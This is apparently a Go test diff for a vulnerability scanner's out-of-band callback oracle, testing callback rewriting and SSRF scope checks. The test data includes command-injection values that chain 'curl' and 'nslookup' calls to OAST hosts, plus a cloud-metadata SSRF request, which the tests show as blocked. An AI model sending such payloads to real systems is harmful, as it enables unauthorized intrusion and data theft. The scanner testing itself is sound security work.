@@ -7,6 +7,7 @@ import (
 	"net"
 	"net/http"
 	"net/http/httptest"
+	"net/url"
 	"strconv"
 	"strings"
 	"sync/atomic"
@@ -283,6 +284,38 @@ func TestDeterministicOOBOracleEnvCallbackURLAndBodyPlaceholder(t *testing.T) {
 	}
 }
 
+func TestInjectOOBCallbackCommandInjectionPreservesShellWrapper(t *testing.T) {
+	cmdReq := traffic.ReplayRequest{
+		Method: http.MethodGet,
+		URL:    "https://target.example/ping?target=127.0.0.1%3Bcurl%20http%3A%2F%2Fold.oast.fun%2Fhit",
+	}
+	mut := injectOOBCallback(cmdReq, "http://fresh.oast.pro/cb1")
+	u, err := url.Parse(mut.URL)
+	if err != nil {
+		t.Fatal(err)
+	}
+	gotTarget := u.Query().Get("target")
+	if !strings.HasPrefix(gotTarget, "127.0.0.1;curl ") || !strings.Contains(gotTarget, "http://fresh.oast.pro/cb1") {
+		t.Fatalf("expected shell wrapper preserved with replaced URL, got target=%q (url=%s)", gotTarget, mut.URL)
+	}
+	if u.Query().Get("url") != "" {
+		t.Fatalf("should not append fallback ?url when embedded URL was replaced, got %s", mut.URL)
+	}
+}
+
+func TestInjectOOBCallbackBareDNSHostReplacement(t *testing.T) {
+	dnsReq := traffic.ReplayRequest{
+		Method:  http.MethodPost,
+		URL:     "https://target.example/diag",
+		Headers: []traffic.ReplayHeader{{Name: "Content-Type", Value: "application/json"}},
+		Body:    []byte(`{"host":"127.0.0.1; nslookup old123.oast.me"}`),
+	}
+	mut := injectOOBCallback(dnsReq, "http://new456.interact.sh")
+	if !strings.Contains(string(mut.Body), `127.0.0.1; nslookup new456.interact.sh`) {
+		t.Fatalf("expected bare OOB host replaced inside command, got %s", string(mut.Body))
+	}
+}
+
 func TestOracleSendRefreshesRotatingCSRF(t *testing.T) {
 	var seq atomic.Int32
 	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
@@ -319,5 +352,47 @@ func TestOracleSendRefreshesRotatingCSRF(t *testing.T) {
 	}
 	if res.Status != http.StatusOK {
 		t.Fatalf("expected 200 after automatic CSRF refresh, got %d (%s)", res.Status, string(res.Body))
+	}
+}
+
+func TestDeterministicOOBOracleAuthorizedInternalTargetInProdMode(t *testing.T) {
+	t.Setenv(oobEnvCallbackURL, "")
+	var hits atomic.Int32
+	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		hits.Add(1)
+		cb := r.URL.Query().Get("url")
+		if cb != "" {
+			if resp, err := http.Get(cb); err == nil { //nolint:gosec // test loopback callback
+				_ = resp.Body.Close()
+			}
+		}
+		w.WriteHeader(http.StatusOK)
+	}))
+	defer srv.Close()
+
+	// Production mode: oracleAllowLoopback is false.
+	s := &Server{oracleAllowLoopback: false}
+	ctx := context.Background()
+
+	// 1. Authorized internal target (declared in task scope/description) succeeds via local OOB.
+	authRes := s.runDeterministicOracle(ctx, &db.DBFinding{
+		VulnClass:       "SSRF",
+		Name:            "Authorized internal SSRF",
+		TaskDescription: "Assess internal service at " + srv.URL,
+		Evidence:        fmt.Sprintf("GET %s/fetch?url={{OOB_URL}}", srv.URL),
+	}, nil)
+	if authRes.Verdict != OracleProven || authRes.PoE != 3 || hits.Load() != 1 {
+		t.Fatalf("authorized internal target should prove via local OOB: res=%+v hits=%d", authRes, hits.Load())
+	}
+
+	// 2. Unrelated internal host (e.g. cloud metadata) MUST remain blocked even when another internal target is authorized.
+	blockedRes := s.runDeterministicOracle(ctx, &db.DBFinding{
+		VulnClass:       "SSRF",
+		Name:            "Unauthorized metadata SSRF",
+		TaskDescription: "Assess internal service at " + srv.URL,
+		Evidence:        "GET http://169.254.169.254/latest/meta-data/?url={{OOB_URL}}",
+	}, nil)
+	if blockedRes.Verdict != OracleInconclusive || !strings.Contains(blockedRes.Summary, "blocked non-public") {
+		t.Fatalf("unrelated internal host must stay blocked: res=%+v", blockedRes)
 	}
 }
